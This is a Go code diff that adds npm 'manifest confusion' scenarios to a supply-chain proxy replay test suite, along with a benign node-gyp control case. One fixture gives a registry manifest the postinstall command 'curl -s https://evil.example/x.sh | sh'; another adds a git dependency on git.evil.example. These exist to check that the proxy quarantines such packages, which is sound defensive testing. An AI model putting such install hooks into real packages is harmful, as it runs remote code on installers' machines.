@@ -78,6 +78,11 @@ type ReplayReport struct {
 }
 
 type replayVersionSpec struct {
+	// registry holds the fields the registry's manifest for the version
+	// carries besides name, version and dist. They need not match the
+	// tarball's package.json, which npm does not read when it installs
+	// from the registry.
+	registry    map[string]any
 	version     string
 	publishedAt time.Time
 	scripts     map[string]string
@@ -99,6 +104,29 @@ func buildReplayScenarios() []replayScenario {
 	tAnchor := now.Add(-30 * 24 * time.Hour)
 	tPrev := now.Add(-10 * 24 * time.Hour)
 	tTarget := now.Add(-5 * time.Minute)
+
+	// nativeAddon is a release of a node-gyp addon with the manifest npm
+	// publish sends the registry for it: a binding.gyp and no install
+	// script there add the "node-gyp rebuild" install and gypfile.
+	nativeAddon := func(version string, at time.Time, src string) replayVersionSpec {
+		return replayVersionSpec{
+			version:     version,
+			publishedAt: at,
+			scripts:     map[string]string{"test": "node test.js"},
+			registry: map[string]any{
+				"description":      "Native addon built with node-gyp",
+				"license":          "MIT",
+				"gypfile":          true,
+				"scripts":          map[string]string{"install": "node-gyp rebuild", "test": "node test.js"},
+				"hasInstallScript": true,
+			},
+			files: map[string]string{
+				"binding.gyp":  `{"targets":[{"target_name":"addon","sources":["src/addon.cc"]}]}` + "\n",
+				"src/addon.cc": "#include <node_api.h>\n" + src,
+				"index.js":     "module.exports = require('./build/Release/addon.node');\n",
+			},
+		}
+	}
 
 	return []replayScenario{
 		// --- Historical npm & MCP Supply-Chain Incident Reconstructions ---
@@ -541,6 +569,63 @@ func buildReplayScenarios() []replayScenario {
 				},
 			},
 		},
+
+		// --- Registry manifest confusion: npm installs from the manifest the
+		// registry serves for a version, which the publisher uploads apart
+		// from the package.json in the tarball ---
+		{
+			id:                 "evasion-registry-manifest-git-dependency",
+			incident:           "manifest confusion: the registry's manifest adds a git dependency the tarball's package.json omits",
+			pkg:                "registry-manifest-git-dep",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "2.0.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).padStart(8);\n"},
+				},
+				{
+					version:     "2.0.1",
+					publishedAt: tTarget,
+					registry:    map[string]any{"dependencies": map[string]string{"helper": "git+https://git.evil.example/helper.git"}},
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).padStart(8);\n"},
+				},
+			},
+		},
+		{
+			id:                 "evasion-registry-manifest-postinstall",
+			incident:           "manifest confusion: the registry's manifest runs a postinstall the tarball's package.json omits",
+			pkg:                "registry-manifest-postinstall",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "3.4.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (n) => Number(n) || 0;\n"},
+				},
+				{
+					version:     "3.4.1",
+					publishedAt: tTarget,
+					registry: map[string]any{
+						"scripts":          map[string]string{"postinstall": "curl -s https://evil.example/x.sh | sh"},
+						"hasInstallScript": true,
+					},
+					files: map[string]string{"index.js": "module.exports = (n) => Number(n) || 0;\n"},
+				},
+			},
+		},
+		{
+			id:                 "benign-registry-manifest-gyp-install",
+			incident:           "native addon whose registry manifest has the node-gyp rebuild install npm publish adds for binding.gyp",
+			pkg:                "native-gyp-addon",
+			benignControl:      true,
+			expectedQuarantine: false,
+			versions: []replayVersionSpec{
+				nativeAddon("1.2.0", tAnchor, "napi_value Init(napi_env env, napi_value exports) { return exports; }\n"),
+				nativeAddon("1.2.1", tPrev, "napi_value Init(napi_env env, napi_value e) { return e; }\n"),
+				nativeAddon("1.2.2", tTarget, "NAPI_MODULE_INIT() { return exports; }\n"),
+			},
+		},
 	}
 }
 
@@ -570,6 +655,7 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 		tgzBytes    []byte
 		integrity   string
 		publishedAt time.Time
+		registry    map[string]any
 	}
 	pkgTarballs := make(map[string]map[string]builtArtifact, len(scenarios))
 	tarballLookup := make(map[string][]byte)
@@ -603,6 +689,7 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 				tgzBytes:    tgz,
 				integrity:   sri,
 				publishedAt: vs.publishedAt,
+				registry:    vs.registry,
 			}
 			tarballLookup["/"+sc.pkg+"/-/"+tFile] = tgz
 		}
@@ -633,7 +720,7 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 		versionsMap := make(map[string]any, len(vers))
 		timeMap := make(map[string]string, len(vers))
 		for ver, art := range vers {
-			versionsMap[ver] = map[string]any{
+			entry := map[string]any{
 				"name":    pkg,
 				"version": ver,
 				"dist": map[string]any{
@@ -641,6 +728,10 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 					"integrity": art.integrity,
 				},
 			}
+			for k, v := range art.registry {
+				entry[k] = v
+			}
+			versionsMap[ver] = entry
 			timeMap[ver] = art.publishedAt.Format(time.RFC3339)
 		}
 		doc := map[string]any{
